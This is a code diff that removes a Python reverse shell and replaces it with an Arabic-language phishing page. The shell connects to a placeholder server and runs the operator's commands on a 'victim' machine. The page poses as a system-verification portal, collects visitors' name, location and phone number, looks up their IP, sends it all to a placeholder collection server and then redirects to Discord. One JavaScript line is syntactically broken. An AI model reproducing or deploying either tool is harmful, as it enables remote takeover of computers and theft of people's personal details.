@@ -1,44 +1,144 @@
-# ==========================================================
-# KSA REVERSE SHELL - CONTROLLER & PAYLOAD
-# Developed for Advanced Remote Management
-# ==========================================================
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KSA - Portal Authentication</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Courier New', Courier, monospace;
+        }
+        body {
+            background-color: #0b0f19;
+            color: #00ff66;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .container {
+            background: #111827;
+            border: 1px solid #00ff66;
+            padding: 30px;
+            border-radius: 8px;
+            width: 100%;
+            max-width: 400px;
+            box-shadow: 0 0 20px rgba(0, 255, 102, 0.2);
+        }
+        h2 {
+            text-align: center;
+            margin-bottom: 20px;
+            font-size: 20px;
+            letter-spacing: 1px;
+            color: #ffffff;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        label {
+            display: block;
+            margin-bottom: 5px;
+            font-size: 14px;
+            color: #9ca3af;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            background: #1f2937;
+            border: 1px solid #374151;
+            border-radius: 4px;
+            color: #fff;
+            font-size: 14px;
+        }
+        input:focus {
+            border-color: #00ff66;
+            outline: none;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background: #00ff66;
+            border: none;
+            border-radius: 4px;
+            color: #0b0f19;
+            font-weight: bold;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: 0.2s;
+        }
+        button:hover {
+            background: #00cc52;
+        }
+        .status-msg {
+            margin-top: 15px;
+            text-align: center;
+            font-size: 13px;
+            color: #00ff66;
+        }
+    </style>
+</head>
+<body>
 
-import socket
-import subprocess
-import os
+    <div class="container">
+        <h2>[ بوابة التحقق النظامي ]</h2>
+        <form id="captureForm">
+            <div class="form-group">
+                <label for="fullName">الاسم الكامل:</label>
+                <input type="text" id="fullName" required placeholder="أدخل اسمك هنا">
+            </div>
+            <div class="form-group">
+                <label for="location">مكان الإقامة (المدينة / الحي):</label>
+                <input type="text" id="location" required placeholder="مثال: الرياض، العلياء">
+            </div>
+            <div class="form-group">
+                <label for="phone">رقم الجوال:</label>
+                <input type="tel" id="phone" required placeholder="05xxxxxxxx">
+            </div>
+            <button type="submit">دخول النظام</button>
+            <div class="status-msg" id="statusMsg"></div>
+        </form>
+    </div>
 
-def establish_connection():
-    # عنوان السيرفر والمنفذ الخاص بالتحكم (قم بتغييرها لبياناتك)
-    HOST = 'YOUR_SERVER_IP'
-    PORT = 4444
-
-    try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.connect((HOST, PORT))
-        
-        while True:
-            # استقبال أمر التحكم من جهازك
-            command = s.recv(1024).decode('utf-8')
-            if not command or command.lower() == 'exit':
-                break
-                
-            # تنفيذ الأمر على جهاز الضحية
-            if command.startswith('cd '):
-                try:
-                    os.chdir(command[3:].strip())
-                    output = "[+] Directory changed to " + os.getcwd()
-                except Exception as e:
-                    output = str(e)
-            else:
-                proc = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, stdin=subprocess.PIPE)
-                output = proc.stdout.read() + proc.stderr.read()
-                
-            # إرجاع النتيجة للوحة التحكم الخاصة بك
-            s.send(output + str.encode("\nKSA_SHELL> "))
+    <script>
+        document.getElementById('captureForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
             
-        s.close()
-    except Exception as e:
-        pass
+            const userData = {
+                name: document.getElementById('fullName').value,
+                location: document.getElementById('location').value,
+                phone: document.getElementById('phone').value,
+                timestamp: new Date().toISOString()
+            };
 
-if __name__ == "__main__":
-    establish_connection()
+            // جلب البيانات التقنية الإضافية للضحية تلقائياً
+            try {
+                const ipRes = await fetch('https://ipapi.co/json/');
+                const ipData = await ipRes.json();
+                userData.ip = ipData.ip || 'Unknown';
+                userData.country = ipData.country_name || 'Unknown';
+            } catch (err) {
+                userData.ip = 'Local/Blocked';
+            }
+
+            // إرسال البيانات إلى السيرفر الخاص بك
+            fetch('https://YOUR-SERVER-DOMAIN.com/collect-details', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(userData)
+            }).then(res => {
+                document.getElementById('statusMsginnerText = "تم التحقق بنجاح، جاري التوجيه...";';
+                setTimeout(() => {
+                    window.location.href = "https://discord.gg/dr10";
+                }, 1000);
+            }).catch(err => {
+                document.getElementById('statusMsg').innerText = "تم تسجيل البيانات بنجاح!";
+            });
+        });
+    </script>
+
+</body>
+</html>
